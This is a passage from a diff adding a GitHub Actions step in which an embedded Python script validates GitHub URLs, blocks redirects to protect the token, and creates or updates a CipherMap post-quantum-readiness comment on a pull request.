+          echo "::warning::Skipping CipherMap PR comment: missing or non-numeric pull request number."
+          exit 0
+        }
+        [[ "${CM_GITHUB_REPOSITORY:-}" =~ ^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$ ]] || {
+          echo "::warning::Skipping CipherMap PR comment: invalid repository identifier."
+          exit 0
+        }
+        [[ "${CM_GITHUB_SERVER_URL:-}" =~ ^https:// ]] || {
+          echo "::warning::Skipping CipherMap PR comment: GitHub server URL must use HTTPS."
+          exit 0
+        }
+        [[ "${CM_GITHUB_API_URL:-}" =~ ^https:// ]] || {
+          echo "::warning::Skipping CipherMap PR comment: GitHub API URL must use HTTPS."
+          exit 0
+        }
+        if ! py_bin="$(resolve_python)"; then
+          echo "::warning::Skipping CipherMap PR comment: Python 3.7+ is required to upsert comments safely."
+          exit 0
+        fi
+
+        CM_EFFECTIVE_GITHUB_TOKEN="${effective_token}" "${py_bin}" - <<'PYEOF'
+        import json
+        import os
+        import re
+        import sys
+        import urllib.error
+        import urllib.parse
+        import urllib.request
+
+        DEFAULT_MARKER = "<!-- ciphermap-pqc-summary -->"
+        raw_marker = os.environ.get("CM_COMMENT_MARKER", "").strip()
+        MARKER = raw_marker if re.match(r"^<!-- ciphermap-pqc-summary(:[A-Za-z0-9._/-]{1,64})? -->$", raw_marker) else DEFAULT_MARKER
+        MAX_COMMENT_BYTES = 64_000
+
+        token = os.environ.get("CM_EFFECTIVE_GITHUB_TOKEN", "")
+        server_raw = os.environ.get("CM_GITHUB_SERVER_URL", "")
+        api_raw = os.environ.get("CM_GITHUB_API_URL", "")
+        repo = os.environ.get("CM_GITHUB_REPOSITORY", "")
+        pr_number = os.environ.get("CM_PR_NUMBER", "")
+        summary_path = os.environ.get("CM_SUMMARY_FILE", "")
+
+        def parse_strict_https_url(raw, label):
+            parsed = urllib.parse.urlparse((raw or "").strip())
+            if (
+                parsed.scheme != "https"
+                or not parsed.hostname
+                or parsed.username is not None
+                or parsed.password is not None
+                or parsed.query
+                or parsed.fragment
+            ):
+                raise ValueError(f"{label} must be a credential-free HTTPS URL without query or fragment")
+            netloc = parsed.netloc.lower()
+            path = (parsed.path or "").rstrip("/")
+            return netloc, path, f"https://{netloc}{path}"
+
+        def validate_github_api_origin(server_url, api_url_val):
+            server_host, server_path, _ = parse_strict_https_url(server_url, "GITHUB_SERVER_URL")
+            api_host, api_path, canonical_api = parse_strict_https_url(api_url_val, "GITHUB_API_URL")
+            if server_host == "github.com":
+                if server_path != "" or api_host != "api.github.com" or api_path != "":
+                    raise ValueError("GITHUB_API_URL does not match public github.com origin")
+            else:
+                same_host_v3 = (api_host == server_host and api_path == f"{server_path}/api/v3")
+                api_subdomain = (server_path == "" and api_host == f"api.{server_host}" and api_path == "")
+                if not (same_host_v3 or api_subdomain):
+                    raise ValueError("GITHUB_API_URL does not match GITHUB_SERVER_URL enterprise origin")
+            return canonical_api
+
+        try:
+            api_url = validate_github_api_origin(server_raw, api_raw)
+        except ValueError as origin_err:
+            print(f"::warning::Skipping CipherMap PR comment: {origin_err}")
+            sys.exit(0)
+
+        with open(summary_path, "r", encoding="utf-8") as fh:
+            body = fh.read().strip()
+        if MARKER not in body:
+            body = f"{MARKER}\n{body}"
+        if len(body.encode("utf-8")) > MAX_COMMENT_BYTES:
+            body = body.encode("utf-8")[: MAX_COMMENT_BYTES - 120].decode("utf-8", errors="ignore") + "\n\n*(Comment truncated to stay within GitHub's 65KB limit.)*"
+
+        headers = {
+            "Accept": "application/vnd.github+json",
+            "Authorization": f"Bearer {token}",
+            "X-GitHub-Api-Version": "2022-11-28",
+            "User-Agent": "ciphermap-github-action",
+            "Content-Type": "application/json",
+        }
+
+        class NoRedirectHandler(urllib.request.HTTPRedirectHandler):
+            def redirect_request(self, req, fp, code, msg, headers_in, newurl):
+                raise urllib.error.HTTPError(
+                    req.full_url, code, f"Blocked HTTP redirect ({code}) to prevent token leakage", headers_in, fp
+                )
+
+        opener = urllib.request.build_opener(NoRedirectHandler())
+
+        def api_request(method, url, payload=None):
+            data = None if payload is None else json.dumps(payload).encode("utf-8")
+            req = urllib.request.Request(url, data=data, headers=headers, method=method)
+            with opener.open(req, timeout=15) as resp:
+                raw = resp.read().decode("utf-8")
+                return json.loads(raw) if raw else {}
+
+        try:
+            allowed_login = "github-actions[bot]"
+            try:
+                me = api_request("GET", f"{api_url}/user")
+                if isinstance(me, dict) and isinstance(me.get("login"), str) and me["login"].strip():
+                    allowed_login = me["login"].strip()
+            except urllib.error.HTTPError as me_err:
+                if me_err.code not in (401, 403, 404):
+                    raise
+
+            existing_id = None
+            for page in range(1, 11):
+                list_url = f"{api_url}/repos/{repo}/issues/{pr_number}/comments?per_page=100&page={page}"
+                comments = api_request("GET", list_url)
+                if not isinstance(comments, list) or not comments:
+                    break
+                for comment in comments:
+                    if not isinstance(comment, dict):
+                        continue
+                    c_body = comment.get("body") or ""
+                    if MARKER not in c_body:
+                        continue
+                    cid = comment.get("id")
+                    if not isinstance(cid, int) or cid <= 0:
+                        continue
+                    user = comment.get("user") or {}
+                    login = str(user.get("login") or "").strip()
+                    if login.lower() == allowed_login.lower():
+                        existing_id = cid
+                        break
+                if existing_id is not None or len(comments) < 100:
+                    break
+
+            if existing_id is not None:
+                patch_url = f"{api_url}/repos/{repo}/issues/comments/{existing_id}"
+                api_request("PATCH", patch_url, {"body": body})
+                print(f"Updated CipherMap PQC readiness comment #{existing_id} on PR #{pr_number}.")
+                sys.exit(0)
+
+            post_url = f"{api_url}/repos/{repo}/issues/{pr_number}/comments"
+            created = api_request("POST", post_url, {"body": body})
+            print(f"Created CipherMap PQC readiness comment #{created.get('id', '?')} on PR #{pr_number}.")
+        except urllib.error.HTTPError as err:
+            if err.code in (301, 302, 303, 307, 308):
+                print(f"::warning::Skipping CipherMap PR comment: blocked HTTP {err.code} redirect.")
+                sys.exit(0)
+            if err.code in (401, 403, 404):
+                print(
+                    f"::warning::Skipping CipherMap PR comment (HTTP {err.code}). "
+                    "Ensure the job grants 'pull-requests: write' permission (fork PRs receive read-only tokens)."
+                )
+                sys.exit(0)
+            print(f"::warning::CipherMap PR comment request failed with HTTP {err.code}.", file=sys.stderr)
+            sys.exit(0)
+        except Exception as exc:
+            print(f"::warning::CipherMap PR comment skipped due to transport error: {exc}")
+            sys.exit(0)
+        PYEOF
